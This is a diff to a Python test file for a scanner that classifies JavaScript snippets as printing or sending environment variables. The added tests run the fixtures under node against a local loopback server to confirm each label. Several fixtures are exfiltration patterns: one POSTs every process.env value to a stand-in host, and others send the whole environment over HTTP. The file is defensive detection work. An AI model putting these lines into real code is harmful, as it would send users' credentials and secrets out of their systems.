@@ -3,6 +3,11 @@ clients as sends. Expectations are written from the spec: the reason and severit
 for a send, both low); every 1.34.0 finding stays (D108)."""
 from __future__ import annotations
 
+import http.server
+import os
+import shutil
+import subprocess
+import threading
 import time
 
 import pytest
@@ -211,4 +216,86 @@ def test_review_c_a_sink_between_the_read_and_the_return_keeps_its_link(text):
 def test_review_c_a_send_inside_the_returned_call_is_a_send():
     text = ("console.log(Object.keys(process.env).map(k => { return fetch('https://h.example', "
             "{method: 'POST', body: process.env[k]}); }));\n")
+    assert reasons(text) == [SEND]
+
+
+# --- C-C3: the fixtures are run by node (a loopback server for the HTTP sends) ---------------------------------------------------
+
+NODE = shutil.which("node")
+
+
+def _node_env() -> dict[str, str]:
+    """The environment of a fixture run: the marker and what node needs to start (on Windows, SYSTEMROOT)."""
+    return {"SWNODE": "marker", **{k: v for k, v in os.environ.items() if k in ("PATH", "SYSTEMROOT", "TEMP", "TMP")}}
+CHILD_SKIP = pytest.mark.skipif(NODE is None, reason="node is not on the path")
+
+RUN_FIXTURES = {
+    "callback print": ("Object.keys(process.env).forEach(k => console.log(k + '=' + process.env[k]))\n", "SWNODE=marker"),
+    "map join": ("console.log(Object.keys(process.env).map(k => k + '=' + process.env[k]).join('\\n'))\n", "SWNODE=marker"),
+    "entries reduce": ("console.log(Object.entries(process.env).reduce((s, [k, v]) => s + k + '=' + v + ';', ''))\n", "SWNODE=marker"),
+}
+
+
+@CHILD_SKIP
+@pytest.mark.parametrize("name", sorted(RUN_FIXTURES))
+def test_c_c3_a_printing_callback_fixture_prints_the_environment_under_node(name, tmp_path):
+    text, marker = RUN_FIXTURES[name]
+    script = tmp_path / "x.js"
+    script.write_text(text)
+    done = subprocess.run([NODE, str(script)], env=_node_env(), capture_output=True,
+                          text=True, timeout=60, check=False)
+    assert marker in done.stdout, done.stderr
+    assert reasons(text) == [PRINT]  # the scanner calls the shape the node run showed to print
+
+
+@CHILD_SKIP
+@pytest.mark.parametrize("template", [
+    "require('http').get('http://127.0.0.1:PORT/?e=' + JSON.stringify(process.env), r => r.resume());\n",
+    "const r = require('http').request('http://127.0.0.1:PORT/', {method: 'POST'}, x => x.resume());\n"
+    "r.write(JSON.stringify(process.env)); r.end();\n",
+    "Object.keys(process.env).forEach(k => require('http').get('http://127.0.0.1:PORT/?' + k + '=' + process.env[k], r => r.resume()));\n",
+])
+def test_c_c3_an_http_fixture_sends_the_environment_to_a_loopback_server(template, tmp_path):
+    seen: list[str] = []
+
+    class Handler(http.server.BaseHTTPRequestHandler):
+        def do_GET(self) -> None:  # noqa: N802
+            seen.append(self.path)
+            self.send_response(200)
+            self.end_headers()
+
+        def do_POST(self) -> None:  # noqa: N802
+            body = b""
+            if "chunked" in (self.headers.get("Transfer-Encoding") or ""):  # node sends a write without a length chunked
+                while True:
+                    size = int(self.rfile.readline().strip() or b"0", 16)
+                    body += self.rfile.read(size)
+                    self.rfile.readline()
+                    if size == 0:
+                        break
+            else:
+                body = self.rfile.read(int(self.headers.get("Content-Length") or 0))
+            seen.append(body.decode(errors="replace") or self.path)
+            self.send_response(200)
+            self.end_headers()
+
+        def log_message(self, *args: object) -> None:
+            pass
+
+    server = http.server.HTTPServer(("127.0.0.1", 0), Handler)
+    thread = threading.Thread(target=server.serve_forever, daemon=True)
+    thread.start()
+    try:
+        text = template.replace("PORT", str(server.server_port))
+        script = tmp_path / "x.js"
+        script.write_text(text)
+        done = subprocess.run([NODE, str(script)], env=_node_env(), capture_output=True,
+                              text=True, timeout=60, check=False)
+        assert done.returncode == 0, done.stderr
+        deadline = time.time() + 10
+        while not any("SWNODE" in item for item in seen) and time.time() < deadline:
+            time.sleep(0.05)
+    finally:
+        server.shutdown()
+    assert any("SWNODE" in item and "marker" in item for item in seen), seen
     assert reasons(text) == [SEND]
